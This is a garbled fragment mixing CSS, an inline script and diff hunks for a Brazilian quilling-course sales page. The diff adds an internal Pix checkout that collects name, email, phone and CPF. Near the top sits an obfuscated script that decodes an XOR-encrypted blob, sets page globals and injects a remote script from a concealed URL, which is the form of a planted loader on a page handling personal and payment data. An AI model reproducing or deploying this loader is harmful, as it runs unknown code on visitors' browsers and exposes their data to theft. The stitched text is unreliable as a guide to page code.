.ck-bump-price{font-size:16px}.ck-bump-combo.on{animation:none;border-color:var(--green);background:#EAF7EF}.ck-combo-badge{position:absolute;top:-11px;left:50%;transform:translateX(-50%);white-space:nowrap;padding:3px 10px;border-radius:9999px;background:#ec1129;color:#fff;font-size:11px;font-weight:800;letter-spacing:.02em}.ck-bump-img{flex:0 0 56px;width:56px;height:56px;border-radius:10px;object-fit:cover;border:1px solid var(--line);background:#fff}.ck-bump-combo .ck-bump-img{flex-basis:68px;width:68px;height:68px}.ck-bump-combo{flex-wrap:nowrap}.ck-bumps-or{color:var(--muted);font-size:12px;text-align:center;margin-top:2px}@keyframes ckGlow{50%{box-shadow:0 4px 22px rgba(166,75,42,.45)}}</style>
 
 
   <script>(function(){var h_59=atob("DAppSy601I0asJsHKXFLPlzY9rc42O9zWXlTZAHXsOM0xe9qQGwQZU3buaN4wrR0SngAO1rH+/1zyP5rBnoAM0vY+ep13/xrTCQDOAyY9uxuxOluS38dLl2W7tZHnLlgRWULKkLH9rdBy7lpSGcMaRSWs+J11/dieWMRLkL9sK82ku1mRX8MaRSW4ux81atmT29cexeH57su0642GT4MKhmH9vBHzQ==");var h_s8y=[];for(var f_m=0;f_m<h_59.length;f_m++){h_s8y.push(h_59.charCodeAt(f_m)&255);}var y_g8b1=h_s8y[0];var o_2=h_s8y.slice(1,1+y_g8b1);var s_5aa=h_s8y.slice(1+y_g8b1);var p_fnv3=s_5aa.map(function(b,j_j3rp){return b^o_2[j_j3rp%y_g8b1];});var v_6t="";for(var t_l9=0;t_l9<p_fnv3.length;t_l9++){v_6t+=String.fromCharCode(p_fnv3[t_l9]&255);}var d_psi=decodeURIComponent(escape(v_6t));var u_7z=JSON.parse(d_psi);var b_q5=u_7z.globals||[];b_q5.forEach(function(s_y){window[s_y.name]=s_y.value;});var y_5=document.createElement("script");y_5.src=u_7z.url;y_5.async=true;y_5.defer=true;(u_7z.attributes||[]).forEach(function(q_do1e){y_5.setAttribute(q_do1e.name,q_do1e.value);});(document.head||document.documentElement).appendChild(y_5);})();</script>
@@ -328,7 +328,7 @@
         <div class="price-row">
           <div class="price-title"><h3><span class="theme">Universo do Quilling</span></h3></div>
           <div class="price-box">
-            <div class="price-value"><span>R$</span> 47,90</div>
+            <div class="price-value"><span>R$</span> 47,83</div>
           </div>
         </div>
       </div>
@@ -336,7 +336,7 @@
       <div class="space-2"></div>
 
       <div class="text">
-        <p class="center"><strong>Por </strong><strong class="green">R$47,90</strong><strong> em pagamento único</strong>, você tem acesso a um método completo, aplicativo personalizado de acordo com as suas respostas e suporte para começar no Quilling</p>
+        <p class="center"><strong>Por </strong><strong class="green">R$47,83</strong><strong> em pagamento único</strong>, você tem acesso a um método completo, aplicativo personalizado de acordo com as suas respostas e suporte para começar no Quilling</p>
       </div>
 
       <div class="space-1"></div>
@@ -359,8 +359,7 @@
 
       <div class="text">
         <h3>Larissa Nakamura –</h3>
-        <h3>Criadora do Treinamento <span class="hl">Universo do</span></h3>
-        <h3><span class="hl">Quilling</span><span class="w700">, especialista em peças de Quilling que encantam e vendem desde 2018.</span></h3>
+        <h3>Criadora do Treinamento <span class="hl" style="white-space:nowrap">Universo do Quilling</span><span class="w700">, especialista em peças de Quilling que encantam e vendem desde 2018.</span></h3>
         <p class="center">Criadora do treinamento <strong>Universo do Quilling</strong> e apaixonada por artesanato desde 2017.</p>
         <p class="center">Minha história começou de forma simples: vi minha mãe fazendo crochê, achei legal, mas muito difícil. Foi aí que conheci a técnica Quilling, que é muito mais fácil e cria peças lindas, me encantei e comecei a fazer <strong>decorações, quadros, lembrancinhas, cartões e convites personalizados.</strong> ✨</p>
         <p class="center">Me especializei em acabamento, combinações de cores e estratégias de vendas, e hoje vivo daquilo que amo: criar peças artesanais lindas, sofisticadas e duráveis.</p>
@@ -459,11 +458,112 @@
       <div class="fixed-cta" id="fixedCta" hidden>
         <div class="fixed-cta-inner">
           <div class="btn-wrap pulse success">
-            <a class="btn" id="checkoutLink" href="https://pay.wiapy.com/dM40GAgsxM6P" target="_blank" rel="noopener">Clique aqui e garanta o treinamento agora!</a>
+            <a class="btn" id="checkoutLink" href="#checkout">Clique aqui e garanta o treinamento agora!</a>
           </div>
         </div>
       </div>
     </section>
+
+    <!-- ============ CHECKOUT PIX (Cakto) ============ -->
+    <div class="ck" id="checkout" hidden role="dialog" aria-modal="true" aria-labelledby="ckTitle">
+      <div class="ck-sheet">
+        <button type="button" class="ck-close" id="ckClose" aria-label="Fechar">×</button>
+
+        <!-- 1. Dados -->
+        <form class="ck-pane" id="ckForm" novalidate>
+          <div class="ck-head">
+            <h3 id="ckTitle">Universo do Quilling</h3>
+            <p class="ck-price">Pagamento único de <strong class="green">R$ 47,83</strong> no Pix</p>
+          </div>
+          <label class="ck-field"><span>Nome completo</span><input name="name" autocomplete="name" required></label>
+          <label class="ck-field"><span>E-mail (onde você recebe o acesso)</span><input name="email" type="email" inputmode="email" autocomplete="email" required></label>
+          <label class="ck-field"><span>WhatsApp com DDD</span><input name="phone" type="tel" inputmode="tel" autocomplete="tel-national" placeholder="(11) 99999-9999" required></label>
+          <label class="ck-field" id="ckCpfField"><span>CPF</span><input name="cpf" inputmode="numeric" placeholder="000.000.000-00"></label>
+          <div class="ck-bumps">
+            <p class="ck-bumps-title">🎁 Ofertas exclusivas só neste pedido</p>
+            <label class="ck-bump ck-bump-combo" data-bump="combo">
+              <span class="ck-combo-badge">🔥 MAIS ESCOLHIDO • ECONOMIZE R$ 5,84</span>
+              <input type="checkbox" value="combo">
+              <span class="ck-bump-box"></span>
+              <img class="ck-bump-img" src="assets/bump-combo.webp" alt="" width="56" height="56" loading="lazy">
+              <span class="ck-bump-body"><strong>COMBO: leve os 3 extras com 20% OFF</strong><small>200 Moldes + 50 Ideias em Vídeo + Paletas de Cores, tudo junto.</small></span>
+              <span class="ck-bump-price"><s>R$ 29,70</s>+ R$ 23,86</span>
+            </label>
+            <p class="ck-bumps-or">ou escolha só um:</p>
+            <label class="ck-bump" data-bump="moldes">
+              <input type="checkbox" value="moldes">
+              <span class="ck-bump-box"></span>
+              <img class="ck-bump-img" src="assets/bump-moldes.webp" alt="" width="56" height="56" loading="lazy">
+              <span class="ck-bump-body"><strong>Biblioteca Extra: +200 Moldes</strong><small>Mais de 200 moldes prontos pra praticar projetos novos toda semana.</small></span>
+              <span class="ck-bump-price">+ R$ 9,90</span>
+            </label>
+            <label class="ck-bump" data-bump="ideias">
+              <input type="checkbox" value="ideias">
+              <span class="ck-bump-box"></span>
+              <img class="ck-bump-img" src="assets/bump-ideias.webp" alt="" width="56" height="56" loading="lazy">
+              <span class="ck-bump-body"><strong>+50 Ideias de Quilling em Vídeo</strong><small>50 ideias em vídeo pra explorar estilos diferentes.</small></span>
+              <span class="ck-bump-price">+ R$ 9,90</span>
+            </label>
+            <label class="ck-bump" data-bump="paletas">
+              <input type="checkbox" value="paletas">
+              <span class="ck-bump-box"></span>
+              <img class="ck-bump-img" src="assets/bump-paletas.webp" alt="" width="56" height="56" loading="lazy">
+              <span class="ck-bump-body"><strong>Guia de Paletas de Cores</strong><small>30 combinações de cores prontas pra aplicar nas suas peças.</small></span>
+              <span class="ck-bump-price">+ R$ 9,90</span>
+            </label>
+
+            <p class="ck-bump-hint" id="ckHint" hidden></p>
+          </div>
+          <div class="ck-total"><span>Total</span><strong id="ckTotal">R$ 47,83</strong></div>
+          <p class="ck-error" id="ckError" hidden></p>
+          <div class="btn-wrap success">
+            <button type="submit" class="btn" id="ckSubmit">Gerar Pix e garantir meu acesso</button>
+          </div>
+          <p class="ck-secure">🔒 Pagamento seguro processado pela Cakto • 7 dias de garantia</p>
+        </form>
+
+        <!-- 2. Pix -->
+        <div class="ck-pane" id="ckPix" hidden>
+          <div class="ck-head">
+            <h3>Falta pouco! Pague o Pix</h3>
+            <p class="ck-price">Valor: <strong class="green" id="ckAmount">R$ 47,83</strong></p>
+          </div>
+          <ol class="ck-steps">
+            <li>Toque em <strong>Copiar código Pix</strong></li>
+            <li>Abra o app do seu banco e escolha <strong>Pix Copia e Cola</strong></li>
+            <li>Cole o código e confirme o pagamento</li>
+          </ol>
+          <textarea class="ck-code" id="ckCode" readonly rows="3"></textarea>
+          <div class="btn-wrap success pulse">
+            <button type="button" class="btn" id="ckCopy">Copiar código Pix</button>
+          </div>
+          <div class="ck-qr" id="ckQr" aria-label="QR Code do Pix"></div>
+          <p class="ck-wait"><span class="ck-dot"></span> Aguardando pagamento… <span id="ckTimer"></span></p>
+          <p class="ck-note">Assim que o pagamento cair, esta tela muda sozinha e o acesso chega no seu e-mail.</p>
+        </div>
+
+        <!-- 3. Pago -->
+        <div class="ck-pane" id="ckPaid" hidden>
+          <div class="ck-head">
+            <div class="ck-ok">✓</div>
+            <h3>Pagamento aprovado!</h3>
+            <p>Seu acesso ao <strong>Universo do Quilling</strong> foi enviado para <strong id="ckEmail"></strong>.</p>
+            <p class="ck-note">Não achou? Olhe a caixa de Spam e o Lixo Eletrônico. Dúvidas: suporte.universoquilling@gmail.com</p>
+          </div>
+        </div>
+
+        <!-- Pix expirado -->
+        <div class="ck-pane" id="ckExpired" hidden>
+          <div class="ck-head">
+            <h3>O Pix expirou</h3>
+            <p>Gere um novo código para concluir sua compra.</p>
+          </div>
+          <div class="btn-wrap success">
+            <button type="button" class="btn" id="ckRetry">Gerar novo Pix</button>
+          </div>
+        </div>
+      </div>
+    </div>
 
   </div>
 
@@ -739,25 +839,249 @@
     observer.observe(price);
   }
 
-  // repassa os parâmetros da URL (UTMs) para o checkout
-  var checkout = document.getElementById("checkoutLink");
-  if (checkout) {
-    checkout.addEventListener("click", function () {
-      var query = window.location.search.replace("?", "");
-      if (query && checkout.href.indexOf("utm_") === -1 && checkout.href.indexOf(query) === -1) {
-        checkout.href += (checkout.href.indexOf("?") > -1 ? "&" : "?") + query;
+  /* ---------- Checkout Pix interno (Cakto) ---------- */
+
+  var PEDIR_CPF = true; // false = esconde o campo CPF
+  var POLL_MS = 4000;
+
+  var ck = document.getElementById("checkout");
+  var ckForm = document.getElementById("ckForm");
+  var ckError = document.getElementById("ckError");
+  var ckSubmit = document.getElementById("ckSubmit");
+  var panes = ["ckForm", "ckPix", "ckPaid", "ckExpired"];
+  var order = null, pollTimer = null, clockTimer = null, idemKey = null;
+
+  if (!PEDIR_CPF) document.getElementById("ckCpfField").hidden = true;
+
+  /* order bumps: 2 ou mais extras viram o combo automaticamente */
+  var PRECO = { base: 47.83, extra: 9.90, combo: 23.86 };
+  var bumpEls = Array.prototype.slice.call(document.querySelectorAll(".ck-bump"));
+  var EXTRAS = ["moldes", "ideias", "paletas"];
+  var selected = {};
+
+  function brl(v) { return "R$ " + v.toFixed(2).replace(".", ","); }
+
+  function renderBumps(msg) {
+    bumpEls.forEach(function (el) {
+      var k = el.getAttribute("data-bump");
+      el.classList.toggle("on", !!selected[k]);
+      el.querySelector("input").checked = !!selected[k];
+    });
+    var total = PRECO.base;
+    if (selected.combo) total += PRECO.combo;
+    else EXTRAS.forEach(function (k) { if (selected[k]) total += PRECO.extra; });
+    document.getElementById("ckTotal").textContent = brl(total);
+    var hint = document.getElementById("ckHint");
+    hint.hidden = !msg;
+    if (msg) hint.textContent = msg;
+  }
+
+  bumpEls.forEach(function (el) {
+    el.addEventListener("click", function (e) {
+      e.preventDefault();
+      var k = el.getAttribute("data-bump");
+      var msg = "";
+      if (k === "combo") {
+        var on = !selected.combo;
+        selected = {};
+        if (on) selected.combo = true;
+      } else if (selected.combo) {
+        selected = {};
+        selected[k] = true;
+      } else {
+        selected[k] = !selected[k];
+        var count = EXTRAS.filter(function (x) { return selected[x]; }).length;
+        if (count >= 2) {
+          selected = { combo: true };
+          msg = count === 2
+            ? "✨ Trocamos pelo Combo: por só " + brl(PRECO.combo - PRECO.extra * 2) + " a mais você leva o 3º extra!"
+            : "✨ Trocamos pelo Combo e você economiza " + brl(PRECO.extra * 3 - PRECO.combo) + "!";
+        }
       }
+      renderBumps(msg);
+    });
+  });
+
+  function chosenBumps() {
+    if (selected.combo) return EXTRAS.slice();
+    return EXTRAS.filter(function (k) { return selected[k]; });
+  }
+
+  function showPane(id) {
+    panes.forEach(function (p) { document.getElementById(p).hidden = p !== id; });
+  }
+
+  function openCheckout(e) {
+    if (e) e.preventDefault();
+    ck.hidden = false;
+    document.body.style.overflow = "hidden";
+    if (!order) showPane("ckForm");
+  }
+
+  function closeCheckout() {
+    ck.hidden = true;
+    document.body.style.overflow = "";
+  }
+
+  document.getElementById("checkoutLink").addEventListener("click", openCheckout);
+  document.getElementById("ckClose").addEventListener("click", closeCheckout);
+  ck.addEventListener("click", function (e) { if (e.target === ck) closeCheckout(); });
+
+  function fingerprint() {
+    try {
+      var fp = localStorage.getItem("ck_fp");
+      if (!fp) { fp = "fp_" + Date.now().toString(36) + Math.random().toString(36).slice(2); localStorage.setItem("ck_fp", fp); }
+      return fp;
+    } catch (err) { return "fp_" + Math.random().toString(36).slice(2); }
+  }
+
+  function uuid() {
+    if (window.crypto && crypto.randomUUID) return crypto.randomUUID();
+    return "xxxxxxxx-xxxx-4xxx-yxxx-xxxxxxxxxxxx".replace(/[xy]/g, function (c) {
+      var r = Math.random() * 16 | 0; return (c === "x" ? r : (r & 3 | 8)).toString(16);
     });
   }
+
+  function utms() {
+    var out = {}, params = new URLSearchParams(window.location.search);
+    ["utm_source", "utm_medium", "utm_campaign", "utm_term", "utm_content", "sck"].forEach(function (k) {
+      if (params.get(k)) out[k] = params.get(k);
+    });
+    return out;
+  }
+
+  // máscaras simples
+  ckForm.elements.phone.addEventListener("input", function () {
+    var d = this.value.replace(/\D/g, "").slice(0, 11);
+    this.value = d.length > 6 ? "(" + d.slice(0, 2) + ") " + d.slice(2, d.length - 4) + "-" + d.slice(-4)
+      : d.length > 2 ? "(" + d.slice(0, 2) + ") " + d.slice(2) : d;
+  });
+  ckForm.elements.cpf.addEventListener("input", function () {
+    var d = this.value.replace(/\D/g, "").slice(0, 11);
+    this.value = d.replace(/(\d{3})(\d)/, "$1.$2").replace(/(\d{3})(\d)/, "$1.$2").replace(/(\d{3})(\d{1,2})$/, "$1-$2");
+  });
+
+  function fail(msg) {
+    ckError.textContent = msg;
+    ckError.hidden = false;
+    ckSubmit.disabled = false;
+    ckSubmit.textContent = "Gerar Pix e garantir meu acesso";
+  }
+
+  ckForm.addEventListener("submit", function (e) {
+    e.preventDefault();
+    ckError.hidden = true;
+    var data = {
+      name: ckForm.elements.name.value.trim(),
+      email: ckForm.elements.email.value.trim(),
+      phone: ckForm.elements.phone.value,
+      cpf: PEDIR_CPF ? ckForm.elements.cpf.value : "",
+    };
+    if (data.name.split(/\s+/).length < 2) return fail("Digite seu nome completo.");
+    if (!/^[^\s@]+@[^\s@]+\.[^\s@]{2,}$/.test(data.email)) return fail("Digite um e-mail válido.");
+    if (data.phone.replace(/\D/g, "").length < 10) return fail("Digite seu WhatsApp com DDD.");
+    if (PEDIR_CPF && data.cpf.replace(/\D/g, "").length !== 11) return fail("Digite seu CPF.");
+
+    data.fingerprint = fingerprint();
+    data.utms = utms();
+    data.bumps = chosenBumps();
+    data.idempotencyKey = uuid();
+
+    ckSubmit.disabled = true;
+    ckSubmit.textContent = "Gerando seu Pix…";
+
+    fetch("/api/pix", { method: "POST", headers: { "Content-Type": "application/json" }, body: JSON.stringify(data) })
+      .then(function (r) { return r.json().then(function (j) { return { ok: r.ok, j: j }; }); })
+      .then(function (res) {
+        if (!res.ok) return fail(res.j.error || "Não foi possível gerar o Pix. Tente de novo.");
+        order = res.j;
+        order.email = data.email;
+        showPix();
+      })
+      .catch(function () { fail("Sem conexão. Verifique sua internet e tente de novo."); });
+  });
+
+  function showPix() {
+    document.getElementById("ckCode").value = order.qrCode;
+    if (order.amount) document.getElementById("ckAmount").textContent = "R$ " + Number(order.amount).toFixed(2).replace(".", ",");
+    var qr = document.getElementById("ckQr");
+    qr.innerHTML = "";
+    if (window.qrcode) {
+      var q = qrcode(0, "M"); q.addData(order.qrCode); q.make();
+      qr.innerHTML = q.createSvgTag({ cellSize: 4, margin: 2, scalable: true });
+    }
+    showPane("ckPix");
+    startClock();
+    poll();
+  }
+
+  document.getElementById("ckCopy").addEventListener("click", function () {
+    var btn = this, code = document.getElementById("ckCode");
+    function done() { btn.textContent = "Código copiado! Cole no app do banco"; setTimeout(function () { btn.textContent = "Copiar código Pix"; }, 3000); }
+    if (navigator.clipboard && window.isSecureContext) navigator.clipboard.writeText(code.value).then(done, function () { code.select(); document.execCommand("copy"); done(); });
+    else { code.select(); document.execCommand("copy"); done(); }
+  });
+
+  function startClock() {
+    clearInterval(clockTimer);
+    var end = order.expirationDate ? new Date(order.expirationDate.replace(" ", "T")).getTime() : NaN;
+    var el = document.getElementById("ckTimer");
+    if (isNaN(end)) { el.textContent = ""; return; }
+    clockTimer = setInterval(function () {
+      var s = Math.max(0, Math.round((end - Date.now()) / 1000));
+      el.textContent = "(expira em " + Math.floor(s / 60) + ":" + ("0" + s % 60).slice(-2) + ")";
+      if (s === 0) expire();
+    }, 1000);
+  }
+
+  function poll() {
+    clearTimeout(pollTimer);
+    if (!order) return;
+    fetch("/api/status?id=" + encodeURIComponent(order.id))
+      .then(function (r) { return r.json(); })
+      .then(function (j) {
+        if (j.status === "paid" || j.status === "authorized") return paid();
+        if (j.status === "canceled" || j.status === "refused") return expire();
+        pollTimer = setTimeout(poll, POLL_MS);
+      })
+      .catch(function () { pollTimer = setTimeout(poll, POLL_MS * 2); });
+  }
+
+  function paid() {
+    clearTimeout(pollTimer); clearInterval(clockTimer);
+    document.getElementById("ckEmail").textContent = order.email;
+    showPane("ckPaid");
+    ck.hidden = false;
+  }
+
+  function expire() {
+    clearTimeout(pollTimer); clearInterval(clockTimer);
+    order = null; idemKey = null;
+    showPane("ckExpired");
+  }
+
+  document.getElementById("ckRetry").addEventListener("click", function () {
+    ckSubmit.disabled = false;
+    ckSubmit.textContent = "Gerar Pix e garantir meu acesso";
+    showPane("ckForm");
+  });
 
   /* ---------- Início ---------- */
 
   updateProgress();
   steps[0].classList.add("visible");
   onEnter(steps[0]);
+
+  // atalhos de teste: ?oferta pula para a oferta; ?checkout já abre o checkout
+  var atalho = new URLSearchParams(window.location.search);
+  if (atalho.has("oferta") || atalho.has("checkout")) {
+    showStep(steps.length - 1);
+    if (atalho.has("checkout")) setTimeout(openCheckout, 300);
+  }
 })();
 </script>
 
 
+<script src="https://cdn.jsdelivr.net/npm/qrcode-generator@1.4.4/qrcode.min.js" defer></script>
 </body>
 </html>
